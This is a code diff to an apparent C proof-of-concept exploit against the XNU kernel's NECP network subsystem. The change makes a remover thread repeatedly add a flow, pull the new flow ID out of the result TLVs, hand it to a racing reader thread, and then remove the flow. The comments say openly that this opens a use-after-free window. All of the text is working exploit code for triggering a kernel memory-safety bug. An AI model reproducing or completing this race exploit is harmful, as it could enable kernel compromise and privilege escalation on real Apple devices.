@@ -264,7 +264,12 @@ static void *reader(void *arg)
     return NULL;
 }
 
-/* T2: remove-flow side (action 18). Re-adds then removes to keep racing. */
+/* T2: remove-flow side (action 18). Re-adds a flow, parses its new FLOW_ID
+ * from the ADD_FLOW result TLVs, and atomic-updates g_flow_id so the reader
+ * hits the live flow. Then removes it — opening the race window.
+ *
+ * Without the FLOW_ID refresh, both threads would keep targeting the original
+ * flow X after it was destroyed in the first iteration, never racing again. */
 static void *remover(void *arg)
 {
     uint8_t flow_out[512];
@@ -273,11 +278,27 @@ static void *remover(void *arg)
     memset(scratch, 0, sizeof(scratch));
 
     while (!g_stop) {
-        /* keep a live flow for the reader to hit */
-        (void)necp_action_syscall(g_fd, ACT_ADD_FLOW, g_client_id,
-                                  sizeof(g_client_id), flow_out, sizeof(flow_out));
+        /* 1 — create a fresh flow on the client */
+        int r = necp_action_syscall(g_fd, ACT_ADD_FLOW, g_client_id,
+                                    sizeof(g_client_id), flow_out, sizeof(flow_out));
+        if (r == 0) {
+            /* 2 — extract the new flow_id (NECP_CLIENT_RESULT_FLOW_ID = 16) */
+            uuid_t new_flow;
+            size_t got = tlv_find(flow_out, sizeof(flow_out), RESULT_FLOW_ID,
+                                  new_flow, sizeof(new_flow));
+            if (got == sizeof(new_flow)) {
+                /* Publish the live flow_id for the reader. The 16-byte store is
+                 * a benign userspace data race (no atomicity guarantee), but it
+                 * does not matter here: the race we want to trigger is in the
+                 * kernel, and even a torn read of g_flow_id just makes one
+                 * reader iteration use a stale/random uuid -> EINVAL, harmless. */
+                memcpy((void *)g_flow_id, new_flow, sizeof(new_flow));
+            }
+        }
+        /* 3 — remove the current flow, opening the UAF window for the reader */
         (void)necp_action_syscall(g_fd, ACT_REMOVE_FLOW, g_flow_id,
                                   sizeof(g_flow_id), scratch, sizeof(scratch));
+        memset(flow_out, 0, sizeof(flow_out));
     }
     return NULL;
 }
